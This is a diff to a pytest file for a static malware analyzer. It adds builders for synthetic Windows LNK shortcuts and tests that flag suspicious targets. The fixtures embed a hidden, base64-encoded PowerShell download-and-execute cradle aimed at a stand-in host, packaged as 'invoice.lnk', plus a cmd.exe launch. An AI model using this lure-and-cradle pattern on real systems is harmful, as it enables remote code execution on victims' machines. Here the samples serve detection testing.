@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import base64
 import random
+import struct
 
 import pytest
 
@@ -17,6 +18,40 @@ from analyzers.script import (
 )
 
 _LNK_HEADER = b"\x4c\x00\x00\x00\x01\x14\x02\x00\x00\x00\x00\x00\xc0\x00\x00\x00\x00\x00\x00\x46"
+
+
+def _lnk_header(flags: int) -> bytes:
+    """Builds the fixed 0x4C-byte Shell Link header around the LNK magic/CLSID."""
+    return (
+        _LNK_HEADER
+        + struct.pack("<II", flags, 0x20)  # LinkFlags, FileAttributes
+        + b"\x00" * 24  # times
+        + struct.pack("<III", 0, 0, 1)  # FileSize, IconIndex, ShowCommand
+        + struct.pack("<H", 0)  # HotKey
+        + b"\x00" * 10  # reserved
+    )
+
+
+def _lnk_link_info(path: str, *, unicode: bool) -> bytes:
+    """Builds a minimal LinkInfo carrying ``path`` (ANSI 0x1C or Unicode 0x24)."""
+    if unicode:
+        raw = path.encode("utf-16-le") + b"\x00\x00"
+        return struct.pack("<IIIIIIIII", 0x24 + len(raw), 0x24, 1, 0, 0, 0, 0, 0x24, 0) + raw
+    raw = path.encode("cp1252") + b"\x00"
+    return struct.pack("<IIIIIII", 0x1C + len(raw), 0x1C, 1, 0, 0x1C, 0, 0) + raw
+
+
+def _build_lnk(target: str, args: str, *, unicode: bool = True) -> bytes:
+    """Assembles a synthetic LNK (header + LinkInfo target + StringData arguments)."""
+    flags = 0x2 | 0x20 | (0x80 if unicode else 0)  # HasLinkInfo | HasArguments | IsUnicode
+    raw_args = args.encode("utf-16-le") if unicode else args.encode("cp1252")
+    return (
+        _lnk_header(flags)
+        + _lnk_link_info(target, unicode=unicode)
+        + struct.pack("<H", len(args))
+        + raw_args
+        + b"\x00\x00\x00\x00"  # ExtraData terminal block
+    )
 
 
 def _write(tmp_path, name: str, data: bytes) -> str:
@@ -79,6 +114,19 @@ def test_detect_script_type_lnk_magic(tmp_path):
 
 def test_detect_script_type_lnk_without_magic_is_not_lnk(tmp_path):
     assert detect_script_type(_write(tmp_path, "note.lnk", b"just a plain text file\n")) is None
+
+
+def test_detect_script_type_lnk_magic_wins_before_the_nul_filter(tmp_path):
+    # A real LNK is a binary format full of NUL bytes; the magic check must come first.
+    data = _build_lnk("C:\\Windows\\System32\\cmd.exe", "/c calc")
+    assert b"\x00" in data
+    assert detect_script_type(_write(tmp_path, "x.lnk", data)) == "lnk"
+    assert detect_script_type(_write(tmp_path, "x.bin", data)) == "lnk"
+
+
+def test_detect_script_type_lnk_extension_without_magic_is_none(tmp_path):
+    data = b"\x00" + random.Random(7).randbytes(512)
+    assert detect_script_type(_write(tmp_path, "x.lnk", data)) is None
 
 
 def test_detect_script_type_binary_guard(tmp_path):
@@ -505,3 +553,72 @@ def test_deobf_findings_have_no_address(tmp_path):
     deobf_findings = [f for f in findings if f.kind in deobf_kinds]
     assert {f.kind for f in deobf_findings} == deobf_kinds
     assert all(f.address == "" for f in deobf_findings)
+
+
+# --------------------------------------------------------------------------- #
+# LNK analysis (statically parsed; the target is never executed or resolved)
+# --------------------------------------------------------------------------- #
+_LNK_POWERSHELL_TARGET = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+_LNK_POWERSHELL_PAYLOAD = "IEX (New-Object Net.WebClient).DownloadString('http://example.com/a')"
+
+
+def _lnk_powershell_args() -> str:
+    encoded = _b64(_LNK_POWERSHELL_PAYLOAD.encode("utf-16-le"))
+    return f"-nop -w hidden -enc {encoded}"
+
+
+def test_analyze_script_file_lnk_powershell_encoded(tmp_path):
+    args = _lnk_powershell_args()
+    path = _write(tmp_path, "invoice.lnk", _build_lnk(_LNK_POWERSHELL_TARGET, args))
+
+    findings = analyze_script_file(path, "lnk")
+
+    kinds = {f.kind for f in findings}
+    assert {"lnk_target", "lnk_args"} <= kinds
+    assert ("lnk_suspicious", "lolbin target") in {(f.kind, f.value) for f in findings}
+    assert ("lnk_target", _LNK_POWERSHELL_TARGET) in {(f.kind, f.value) for f in findings}
+    assert ("lnk_args", args) in {(f.kind, f.value) for f in findings}
+    assert ("combo", "Encoded PowerShell Launch") in {(f.kind, f.value) for f in findings}
+    # The encoded payload must be deobfuscated: its decoded URL is a new finding.
+    assert any(
+        f.kind in {"deobf_combo", "deobf_url"} and "example.com" in f.value
+        for f in findings
+    )
+    assert all(f.source == "script" for f in findings)
+    assert all(f.address == "" for f in findings)
+
+
+def test_analyze_script_file_lnk_powershell_encoded_ansi(tmp_path):
+    args = _lnk_powershell_args()
+    path = _write(tmp_path, "legacy.lnk", _build_lnk(_LNK_POWERSHELL_TARGET, args, unicode=False))
+
+    findings = analyze_script_file(path, "lnk")
+
+    assert any(f.kind == "lnk_target" and f.value == _LNK_POWERSHELL_TARGET for f in findings)
+    assert any(f.kind == "combo" and f.value == "Encoded PowerShell Launch" for f in findings)
+
+
+def test_analyze_script_file_lnk_kill_switch_disables_deobf(tmp_path, monkeypatch):
+    monkeypatch.setenv("CROWBAR_SCRIPT_DEOBF", "0")
+    path = _write(
+        tmp_path,
+        "invoice.lnk",
+        _build_lnk(_LNK_POWERSHELL_TARGET, _lnk_powershell_args()),
+    )
+
+    findings = analyze_script_file(path, "lnk")
+
+    assert any(f.kind == "lnk_target" for f in findings)  # raw analysis still runs
+    assert any(f.kind == "combo" and f.value == "Encoded PowerShell Launch" for f in findings)
+    assert not any(f.kind.startswith(("deobf_", "embedded_")) for f in findings)
+
+
+def test_analyze_script_file_corrupt_lnk_returns_list(tmp_path):
+    data = _LNK_HEADER + b"\x00" * (0x4C - len(_LNK_HEADER)) + b"\xff\x00" * 128
+    findings = analyze_script_file(_write(tmp_path, "broken.lnk", data), "lnk")
+
+    assert isinstance(findings, list)
+
+
+def test_analyze_script_file_lnk_missing_file_returns_empty(tmp_path):
+    assert analyze_script_file(str(tmp_path / "missing.lnk"), "lnk") == []
